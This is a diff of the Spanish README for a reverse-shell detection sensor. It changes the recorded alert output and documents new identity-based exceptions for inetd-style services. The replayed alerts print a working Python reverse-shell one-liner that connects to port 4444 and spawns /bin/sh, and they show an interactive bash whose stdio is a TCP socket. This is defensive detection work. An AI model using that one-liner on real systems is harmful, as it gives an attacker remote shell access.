@@ -17,11 +17,17 @@ El repositorio trae una grabación hecha en una máquina virtual mientras dos sh
 ```console
 $ make build
 $ bin/shellwatch replay test/replays/direct-shell.jsonl
-09:45:08.011653 alert incident=1 change=opened severity=critical rule=R1 name=direct-shell pid=75 ppid=74 uid=0 euid=0 comm="bash" file="/usr/bin/bash" args=["bash" "-i"] stdio=[tcp:127.0.0.1:40970->127.0.0.1:4444 tcp:127.0.0.1:40970->127.0.0.1:4444 tcp:127.0.0.1:40970->127.0.0.1:4444] peer=127.0.0.1:4444 lineage=["init" "shell.sh" "bash" "bash"] why=["standard input and output are a TCP socket connected to 127.0.0.1 port 4444" "the program is named like a shell or a script interpreter: bash"]
-09:45:08.402085 alert incident=2 change=opened severity=critical rule=R1 name=direct-shell pid=80 ppid=79 uid=0 euid=0 comm="python3" file="/usr/bin/python3" args=["/usr/bin/python3" "-c" "import os, socket, subprocess\ns = socket.socket()\ns.connect((\"127.0.0.1\", 4444))\nfor fd in (0, 1, 2):\n    os.dup2(s.fileno(), fd)\nsubprocess.call([\"/bin/sh\", \"-i\"])"] stdio=[tcp:127.0.0.1:40982->127.0.0.1:4444 tcp:127.0.0.1:40982->127.0.0.1:4444 tcp:127.0.0.1:40982->127.0.0.1:4444] peer=127.0.0.1:4444 lineage=["init" "shell.sh" "python3" "python3"] why=["standard input and output are a TCP socket connected to 127.0.0.1 port 4444" "the program is named like a shell or a script interpreter: python3"]
+10:10:24.114277 alert incident=1 change=opened severity=critical rule=R1 name=direct-shell pid=74 ppid=73 uid=0 euid=0 comm="bash" file="/usr/bin/bash" args=["bash" "-i"] stdio=[tcp:127.0.0.1:50374->127.0.0.1:4444 tcp:127.0.0.1:50374->127.0.0.1:4444 tcp:127.0.0.1:50374->127.0.0.1:4444] peer=127.0.0.1:4444 lineage=["init" "shell.sh" "bash" "bash"] why=["standard input and output are a TCP socket connected to 127.0.0.1 port 4444" "the program is named like a shell or a script interpreter: bash"]
+10:10:24.552920 alert incident=2 change=opened severity=critical rule=R1 name=direct-shell pid=79 ppid=78 uid=0 euid=0 comm="python3" file="/usr/bin/python3" args=["/usr/bin/python3" "-c" "import os, socket, subprocess\ns = socket.socket()\ns.connect((\"127.0.0.1\", 4444))\nfor fd in (0, 1, 2):\n    os.dup2(s.fileno(), fd)\nsubprocess.call([\"/bin/sh\", \"-i\"])"] stdio=[tcp:127.0.0.1:50386->127.0.0.1:4444 tcp:127.0.0.1:50386->127.0.0.1:4444 tcp:127.0.0.1:50386->127.0.0.1:4444] peer=127.0.0.1:4444 lineage=["init" "shell.sh" "python3" "python3"] why=["standard input and output are a TCP socket connected to 127.0.0.1 port 4444" "the program is named like a shell or a script interpreter: python3"]
 ```
 
 Una alerta es una línea. `incident` numera la intrusión a la que pertenece y `change` dice si esta línea la abre o la agrava. Cada una de esas shells ejecutó después varias órdenes, y todas heredaron la conexión: se cuentan dentro del incidente, no se imprimen como alertas propias. `severity` sigue para qué puede servir la conexión: entrada y salida en la red es `high`, y un programa con nombre de shell sube un escalón. `why` dice qué se vio, con palabras. La segunda alerta se levanta cuando el proceso de Python crea un hijo, antes de que se ejecute ninguna shell: lo que se comprueba es qué son los descriptores, no qué llamadas los pusieron ahí ni cómo se llama el programa. [ADR 0007](docs/adr/0007-direct-shell-is-a-state-of-the-standard-descriptors.md), [ADR 0008](docs/adr/0008-one-alert-per-incident.md)
+
+Algunos programas están en ese estado a propósito: un servicio que inetd o systemd arranca sobre la conexión aceptada la tiene como entrada estándar. Una excepción se lo dice al sensor. Nombra el programa por la identidad de su ejecutable, dispositivo e inodo, y por dónde corre, nunca por su nombre, y tiene que dar un motivo. [docs/exceptions.md](docs/exceptions.md)
+
+```console
+$ sudo bin/shellwatch run -exceptions /etc/shellwatch/exceptions.yaml
+```
 
 En vivo, el sensor calla hasta que algo va mal. `-show` añade los eventos con los que trabaja:
 
@@ -52,7 +58,7 @@ $ sudo bin/shellwatch run -show fork,exec,exit
 | Evento | Cuándo | Qué lleva |
 | --- | --- | --- |
 | `exec` | Un proceso reemplaza su imagen | Quién es y quién lo creó, su uid real y efectivo, el archivo que se ejecuta (dispositivo e inodo, dueño y modo), la ruta que se le pasó a `execve`, los argumentos, su grupo de control, sus espacios de nombres de montaje y de pid, y qué son sus descriptores 0, 1 y 2: el tipo de archivo y su identidad y, si es un socket, su familia, protocolo, estado y sus dos extremos |
-| `fork` | Se crea un proceso. Los hilos no son procesos y no se reportan | Los mismos datos sobre el proceso nuevo |
+| `fork` | Se crea un proceso. Los hilos no son procesos y no se reportan | Los mismos datos sobre el proceso nuevo, salvo la ruta y los argumentos |
 | `exit` | Termina el último hilo de un proceso | Su código de salida, o la señal que lo mató |
 | `snapshot` | Una vez por cada proceso que ya estaba corriendo cuando arrancó el sensor | Los mismos datos que `fork`, más la ruta de su imagen |
 | `cgroup`, `cgroup_gone` | Se crea o se elimina un grupo de control, y una vez por cada grupo que ya existía | Su id y su ruta, que es lo que une un proceso con su contenedor |
@@ -93,6 +99,7 @@ Termina con estado 1 y nombra la comprobación fallida cuando el sensor no puede
 - **Identidades que no se pueden reutilizar ni renombrar.** Un proceso es su pid más su tiempo de arranque: el kernel reutiliza los pid, y el par es único mientras la máquina esté encendida. Un archivo es su dispositivo más su inodo: lo que se ejecuta se identifica por lo que el kernel abrió, no por una ruta que un instante después puede apuntar a otro sitio.
 - **Una tabla de procesos construida solo con los eventos.** El linaje y el contenedor salen de una tabla que nunca mira la máquina: recibe los mismos eventos que se graban, así que una grabación reproduce las mismas respuestas. Guarda un número acotado de procesos, recuerda uno que terminó solo mientras algo que sigue en la tabla desciende de él, y cuenta con que habrá huecos: cuando un pid vuelve con otro tiempo de arranque, se deduce la salida que no se vio.
 - **Detecciones que leen estado, no nombres.** La primera pregunta qué son los descriptores 0, 1 y 2. Un socket de internet que no está en escucha es una señal con cualquier nombre de programa; el nombre solo la hace más urgente. [ADR 0007](docs/adr/0007-direct-shell-is-a-state-of-the-standard-descriptors.md)
+- **Excepciones por identidad.** Lo legítimo se nombra por el dispositivo y el inodo de su ejecutable, que debe ser de root, junto con aquello de lo que desciende o el grupo de control donde corre. Un nombre, una ruta, un enlace o un montaje encima de la ruta ni crean ni burlan una excepción. El archivo se lee de forma estricta y su hash se imprime al arrancar. [ADR 0009](docs/adr/0009-exceptions-by-file-identity.md)
 - **Una alerta por incidente.** Lo que arranca un proceso sospechoso pertenece al mismo incidente. Se levanta una alerta cuando un incidente se abre y de nuevo solo cuando se agrava, sin ningún reloj de por medio, así que una grabación se reproduce con las mismas alertas. [ADR 0008](docs/adr/0008-one-alert-per-incident.md)
 - **Un solo anillo ordenado.** Los eventos viajan por un ring buffer de BPF compartido por todas las CPU, que conserva un único orden global, y las pérdidas se cuentan por tipo de evento.
 - **Un objeto del kernel reproducible.** El objeto embebido en el binario lo construye un compilador fijado a partir de cabeceras fijadas, y CI lo reconstruye y falla ante cualquier diferencia. [ADR 0005](docs/adr/0005-reproducible-kernel-object.md), [ADR 0006](docs/adr/0006-kernel-types-from-the-test-matrix.md)
@@ -128,7 +135,8 @@ Junto a las detecciones: una matriz de evasión que registra, técnica por técn
 
 ## Limitaciones hoy
 
-- Hay una sola detección, y todavía no hay forma de escribirle una excepción. Un servicio que recibe a propósito una conexión como sus descriptores estándar, como hace inetd, levanta una alerta.
+- Hay una sola detección. Un servicio que recibe a propósito una conexión como sus descriptores estándar, como hace inetd, levanta una alerta hasta que se le escribe una [excepción](docs/exceptions.md).
+- Una excepción toma la identidad de un programa cuando arranca el sensor. Después de que una actualización reemplaza el programa hay que reiniciar el sensor, y todavía no se puede nombrar un programa que está dentro de un contenedor.
 - Una shell que llega a la red a través de una tubería, una terminal o un socket local que tiene otro proceso no tiene un socket de red propio y todavía no se detecta. Esa es la siguiente detección.
 - Las alertas se imprimen como texto. Todavía no hay una salida para máquinas.
 - La ruta de una ejecución es la que se le pasó a `execve`, así que puede ser relativa; el archivo que de verdad se ejecuta se identifica por dispositivo e inodo. Los argumentos se cortan a 512 bytes y las rutas a 255, y el corte queda marcado.
